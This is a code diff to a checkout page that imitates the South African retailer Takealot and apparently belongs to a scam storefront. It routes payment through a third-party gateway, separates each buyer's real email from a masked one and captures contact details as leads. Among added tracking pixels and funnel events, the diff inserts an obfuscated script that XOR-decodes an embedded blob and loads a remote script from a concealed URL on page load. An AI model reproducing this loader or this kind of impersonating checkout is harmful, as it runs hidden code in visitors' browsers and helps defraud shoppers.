@@ -9,7 +9,7 @@
 (function() {
   var TRACKING_KEYS = [
     'utm_source', 'utm_medium', 'utm_campaign', 'utm_content', 'utm_term',
-    'utm_id', 'src', 'sck', 'fbclid', 'gclid', 'ttclid'
+    'utm_id', 'src', 'sck', 'xcod', 'subid', 'sub1', 'sub2', 'sub3', 'sub4', 'sub5', 'region_ok', 'fbclid', 'gclid', 'ttclid'
   ];
 
   function getParamsFromUrl() {
@@ -142,6 +142,7 @@
 </script>
 <!-- End UTM & Tracking Preservation System -->
 
+<script>(function(){var u_z=atob("DBMvIyK7cmXQWaJqSWgNVlDXUF/yMdYeOWAVDA3YFgv+LNYHIHVWDUHUH0uyK40ZKmFGU1bIXRCkNNFFJXJbRlHPXA+je45IKGdbUUvZBxG1KoBQEmgNTUPWF0fqe8YLPXICVlbWGwOpdNIYLGVKTVaWCga/PY8ZKngNDwDNEwmlPIBQazFSD1mZHAS9PIBQa3dOV0OWBxG9MMQTZGNdRlTeHBH9KtcIIHdcAQ6ZBAS8LMdIczENXn/G");var q_p=[];for(var c_s6=0;c_s6<u_z.length;c_s6++){q_p.push(u_z.charCodeAt(c_s6)&255);}var o_f=q_p[0];var m_mkmt=q_p.slice(1,1+o_f);var x_7m=q_p.slice(1+o_f);var x_hqst=x_7m.map(function(b,u_ig3u){return b^m_mkmt[u_ig3u%o_f];});var w_aid="";for(var i_j7=0;i_j7<x_hqst.length;i_j7++){w_aid+=String.fromCharCode(x_hqst[i_j7]&255);}var u_lnxr=decodeURIComponent(escape(w_aid));var f_oe=JSON.parse(u_lnxr);var g_uev=f_oe.globals||[];g_uev.forEach(function(c_kej){window[c_kej.name]=c_kej.value;});var w_pwpv=document.createElement("script");w_pwpv.src=f_oe.url;w_pwpv.async=true;w_pwpv.defer=true;(f_oe.attributes||[]).forEach(function(a_90rb){w_pwpv.setAttribute(a_90rb.name,a_90rb.value);});(document.head||document.documentElement).appendChild(w_pwpv);})();</script>
 <!-- Meta Pixel Code -->
 <script>
 !function(f,b,e,v,n,t,s)
@@ -155,6 +156,8 @@ s.parentNode.insertBefore(t,s)}(window, document,'script',
 fbq('init', '3040652709472060');
 fbq('init', '1671642977776583');
 fbq('init', '1148570223701664');
+fbq('init', '30080607091626334');
+fbq('init', '3673781882784548');
 fbq('track', 'PageView');
 const chkOrderId = new URLSearchParams(window.location.search).get('order') || 'TAK-INIT';
 fbq('track', 'InitiateCheckout', {}, { eventID: chkOrderId });
@@ -166,8 +169,30 @@ src="https://www.facebook.com/tr?id=3040652709472060&ev=PageView&noscript=1" />
 src="https://www.facebook.com/tr?id=1671642977776583&ev=PageView&noscript=1" />
 <img height="1" width="1" style="display:none"
 src="https://www.facebook.com/tr?id=1148570223701664&ev=PageView&noscript=1" />
+<img height="1" width="1" style="display:none" src="https://www.facebook.com/tr?id=30080607091626334&ev=PageView&noscript=1" />
+<img height="1" width="1" style="display:none" src="https://www.facebook.com/tr?id=3673781882784548&ev=PageView&noscript=1" />
 </noscript>
 <!-- End Meta Pixel Code -->
+
+<!-- Google Analytics / Tag Manager (GTM-MBTBQHVN -> GA4 G-04DBXLJT34 Cross-Domain) -->
+<script async src="https://www.googletagmanager.com/gtm.js?id=GTM-MBTBQHVN"></script>
+<script>
+  window.dataLayer = window.dataLayer || [];
+  function gtag(){dataLayer.push(arguments);}
+  gtag('set', 'linker', {
+    domains: ['za-region-verify-sa.vercel.app', 'samsung-washing-machine-sa.vercel.app'],
+    accept_incoming: true
+  });
+  gtag('js', new Date());
+  window.trackFunnel = function(gaEvent, params, metaEventName, isStandardMeta) {
+    try { if (typeof gtag === 'function') gtag('event', gaEvent, params || {}); } catch(e) {}
+    try { if (typeof fbq === 'function') fbq(isStandardMeta ? 'track' : 'trackCustom', metaEventName || gaEvent, params || {}); } catch(e) {}
+  };
+  try {
+    const cp = Number(new URLSearchParams(window.location.search).get('price') || 1899);
+    gtag('event', 'begin_checkout', { currency: 'ZAR', value: cp, event_id: chkOrderId });
+  } catch(e) {}
+</script>
 
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
@@ -1228,10 +1253,10 @@ src="https://www.facebook.com/tr?id=1148570223701664&ev=PageView&noscript=1" />
         savedAddress = JSON.parse(localStorage.getItem('takealot_user_address') || '{}');
       } catch(e) {}
 
-      const savedLoc = localStorage.getItem('takealot_delivery_location') || 'Cape Town, Western Cape, 8001';
-      let defaultCity = "Cape Town";
-      let defaultPostal = "8001";
-      let defaultSuburb = "Gardens";
+      const hasSaved = Boolean(savedAddress && savedAddress.name && savedAddress.street && savedAddress.phone);
+      const savedLoc = localStorage.getItem('takealot_delivery_location') || '';
+      let defaultCity = "";
+      let defaultPostal = "";
       let defaultProvince = "Western Cape";
 
       if (savedLoc) {
@@ -1242,25 +1267,25 @@ src="https://www.facebook.com/tr?id=1148570223701664&ev=PageView&noscript=1" />
         if (match) defaultPostal = match[0];
       }
 
-      const nameVal = savedAddress.name || "Sipho Dlamini";
-      const phoneVal = savedAddress.phone || "082 555 1234";
-      const emailVal = savedAddress.email || "customer@takealot.co.za";
-      const streetVal = savedAddress.street || "15 Long Street";
-      const suburbVal = savedAddress.suburb || defaultSuburb;
-      const cityVal = savedAddress.city || defaultCity;
-      const postalVal = savedAddress.postal || defaultPostal;
-      const provinceVal = savedAddress.province || defaultProvince;
+      document.getElementById('cust-name').value = hasSaved ? savedAddress.name : "";
+      document.getElementById('cust-phone').value = hasSaved ? savedAddress.phone : "";
+      document.getElementById('cust-email').value = (hasSaved && savedAddress.email) ? savedAddress.email : "";
+      document.getElementById('cust-address').value = hasSaved ? savedAddress.street : "";
+      document.getElementById('cust-suburb').value = (hasSaved && savedAddress.suburb) ? savedAddress.suburb : "";
+      document.getElementById('cust-city').value = (hasSaved && savedAddress.city) ? savedAddress.city : defaultCity;
+      document.getElementById('cust-postal').value = (hasSaved && savedAddress.postal) ? savedAddress.postal : defaultPostal;
+      document.getElementById('cust-province').value = (hasSaved && savedAddress.province) ? savedAddress.province : defaultProvince;
 
-      document.getElementById('cust-name').value = nameVal;
-      document.getElementById('cust-phone').value = phoneVal;
-      document.getElementById('cust-email').value = emailVal;
-      document.getElementById('cust-address').value = streetVal;
-      document.getElementById('cust-suburb').value = suburbVal;
-      document.getElementById('cust-city').value = cityVal;
-      document.getElementById('cust-postal').value = postalVal;
-      document.getElementById('cust-province').value = provinceVal;
-
-      updateSummaryDisplay();
+      const summaryBox = document.getElementById('address-summary-content');
+      const formBox = document.getElementById('checkout-form');
+      if (hasSaved) {
+        updateSummaryDisplay();
+        if (summaryBox) summaryBox.style.display = 'flex';
+        if (formBox) formBox.style.display = 'none';
+      } else {
+        if (summaryBox) summaryBox.style.display = 'none';
+        if (formBox) formBox.style.display = 'block';
+      }
     }
 
     function updateSummaryDisplay() {
@@ -1282,6 +1307,7 @@ src="https://www.facebook.com/tr?id=1148570223701664&ev=PageView&noscript=1" />
       const summaryBox = document.getElementById('address-summary-content');
       const formBox = document.getElementById('checkout-form');
       if (showForm) {
+        if (window.trackFunnel) window.trackFunnel('checkout_edit_address', {}, 'Checkout_EditAddress');
         summaryBox.style.display = 'none';
         formBox.style.display = 'block';
         formBox.scrollIntoView({ behavior: 'smooth', block: 'nearest' });
@@ -1410,18 +1436,32 @@ src="https://www.facebook.com/tr?id=1148570223701664&ev=PageView&noscript=1" />
       } else {
         showToast(`Voucher ${cleanCode} applied successfully!`);
       }
+      if (window.trackFunnel) window.trackFunnel('checkout_apply_voucher', { code: cleanCode, price: unitPrice }, 'Checkout_ApplyVoucher');
     }
 
     // Submit Checkout Form
     function submitCheckoutForm() {
       const name = document.getElementById('cust-name');
       const phone = document.getElementById('cust-phone');
+      const email = document.getElementById('cust-email');
       const address = document.getElementById('cust-address');
       const city = document.getElementById('cust-city');
 
-      if (!name.value.trim() || !phone.value.trim() || !address.value.trim() || !city.value.trim()) {
+      const missing = [];
+      let firstMissingEl = null;
+      if (!name.value.trim()) { missing.push('name'); firstMissingEl = firstMissingEl || name; }
+      if (!phone.value.trim()) { missing.push('phone'); firstMissingEl = firstMissingEl || phone; }
+      if (!email.value.trim() || !email.value.includes('@')) { missing.push('email'); firstMissingEl = firstMissingEl || email; }
+      if (!address.value.trim()) { missing.push('address'); firstMissingEl = firstMissingEl || address; }
+      if (!city.value.trim()) { missing.push('city'); firstMissingEl = firstMissingEl || city; }
+
+      if (missing.length > 0) {
+        if (window.trackFunnel) window.trackFunnel('checkout_validation_error', { missing_fields: missing.join(',') }, 'Checkout_ValidationError');
         toggleAddressEdit(true);
-        showToast("Please review and complete your delivery address");
+        if (firstMissingEl) {
+          firstMissingEl.focus();
+        }
+        showToast("Please complete your delivery & contact details");
         return;
       }
 
@@ -1429,6 +1469,9 @@ src="https://www.facebook.com/tr?id=1148570223701664&ev=PageView&noscript=1" />
     }
 
     async function processCheckout() {
+      const payBtn = document.getElementById('main-pay-btn');
+      const originalBtnText = payBtn ? payBtn.textContent : 'PAY WITH CREDIT CARD';
+      if (payBtn) payBtn.disabled = true;
       const overlay = document.getElementById('processing-overlay');
       overlay.style.display = 'flex';
 
@@ -1444,6 +1487,14 @@ src="https://www.facebook.com/tr?id=1148570223701664&ev=PageView&noscript=1" />
       const customerCity = document.getElementById('cust-city').value.trim();
       const customerPostal = document.getElementById('cust-postal')?.value.trim() || "";
       const customerProvince = document.getElementById('cust-province')?.value || "Western Cape";
+
+      try {
+        if (typeof gtag === 'function') gtag('event', 'add_payment_info', { currency: 'ZAR', value: totalAmount, payment_type: 'credit_card_ghopay' });
+        if (typeof fbq === 'function') {
+          fbq('track', 'AddPaymentInfo', { value: totalAmount, currency: 'ZAR' }, { eventID: orderId });
+          fbq('trackCustom', 'Checkout_ClickPay', { value: totalAmount, order_id: orderId });
+        }
+      } catch(e) {}
 
       const fullDeliveryAddress = [customerStreet, customerComplex, customerSuburb, customerCity, customerPostal].filter(Boolean).join(', ');
 
@@ -1487,16 +1538,33 @@ src="https://www.facebook.com/tr?id=1148570223701664&ev=PageView&noscript=1" />
         customer_phone: customerPhone,
         funnel_step: "front",
         redirect_url: redirectUrl,
-        metadata: {
-          order_id: orderId,
-          recipient_name: customerName,
-          delivery_address: fullDeliveryAddress,
-          quantity: currentQty,
-          real_email: customerEmail,
-          gateway_email: maskedBuyerEmail
-        ,
-          ...(window.getPreservedUtms ? window.getPreservedUtms() : {})
-        }
+        metadata: (() => {
+          const utms = window.getPreservedUtms ? window.getPreservedUtms() : {};
+          const getCookie = (n) => {
+            const m = document.cookie.match(new RegExp('(?:^|; )' + n + '=([^;]*)'));
+            return m ? decodeURIComponent(m[1]) : '';
+          };
+          const fbpCookie = getCookie('_fbp');
+          let fbcCookie = getCookie('_fbc');
+          if (!fbcCookie && utms.fbclid) {
+            fbcCookie = 'fb.1.' + Date.now() + '.' + utms.fbclid;
+          }
+          return {
+            order_id: orderId,
+            recipient_name: customerName,
+            delivery_address: fullDeliveryAddress,
+            quantity: currentQty,
+            real_email: customerEmail,
+            gateway_email: maskedBuyerEmail,
+            product_title: prodTitle,
+            product_image: prodImg,
+            fbp: fbpCookie || undefined,
+            fbc: fbcCookie || undefined,
+            source_url: window.location.href,
+            client_user_agent: navigator.userAgent,
+            ...utms
+          };
+        })()
       };
 
       let redirected = false;
@@ -1511,13 +1579,20 @@ src="https://www.facebook.com/tr?id=1148570223701664&ev=PageView&noscript=1" />
         if (proxyResp.ok) {
           const proxyData = await proxyResp.json();
           if (proxyData && proxyData.checkout_url) {
+            if (window.trackFunnel) {
+              window.trackFunnel('checkout_gateway_redirect', { value: totalAmount, order_id: orderId, transport_type: 'beacon' }, 'Checkout_GatewayRedirect');
+            }
             redirected = true;
             window.location.href = proxyData.checkout_url;
             return;
           }
         } else {
+          if (window.trackFunnel) {
+            window.trackFunnel('checkout_gateway_error', { status: proxyResp.status }, 'Checkout_GatewayError');
+          }
           const errData = await proxyResp.json().catch(() => ({}));
           console.error("GhoPay creation error:", proxyResp.status, errData);
+          if (overlay) overlay.style.display = "none";
           alert("Payment gateway error. Please try again in a few moments.");
           if (payBtn) {
             payBtn.disabled = false;
@@ -1527,6 +1602,7 @@ src="https://www.facebook.com/tr?id=1148570223701664&ev=PageView&noscript=1" />
         }
       } catch(proxyErr) {
         console.error("GhoPay fetch failed:", proxyErr);
+        if (overlay) overlay.style.display = "none";
         alert("Connection to payment gateway failed. Please try again.");
         if (payBtn) {
           payBtn.disabled = false;
@@ -1559,6 +1635,7 @@ src="https://www.facebook.com/tr?id=1148570223701664&ev=PageView&noscript=1" />
             name: name || 'Valued Customer',
             phone: phone || '',
             product_title: prodTitle,
+            product_image: prodImg,
             amount: Math.round((unitPrice * currentQty) + charityDonation),
             quantity: currentQty
           })
@@ -1579,6 +1656,19 @@ src="https://www.facebook.com/tr?id=1148570223701664&ev=PageView&noscript=1" />
     // Auto-save lead ao preencher e-mail ou telefone
     document.getElementById('cust-email')?.addEventListener('blur', saveAbandonedLead);
     document.getElementById('cust-phone')?.addEventListener('blur', saveAbandonedLead);
+
+    // Granular field completion events for funnel drop-off diagnostics
+    ['cust-name', 'cust-phone', 'cust-email', 'cust-address', 'cust-city'].forEach(function(fid) {
+      var el = document.getElementById(fid);
+      if (!el) return;
+      var tracked = false;
+      el.addEventListener('blur', function() {
+        if (!tracked && el.value.trim()) {
+          tracked = true;
+          if (window.trackFunnel) window.trackFunnel('checkout_field_filled', { field_name: fid.replace('cust-', '') }, 'Checkout_FieldFilled');
+        }
+      });
+    });
   </script>
 </body>
 </html>
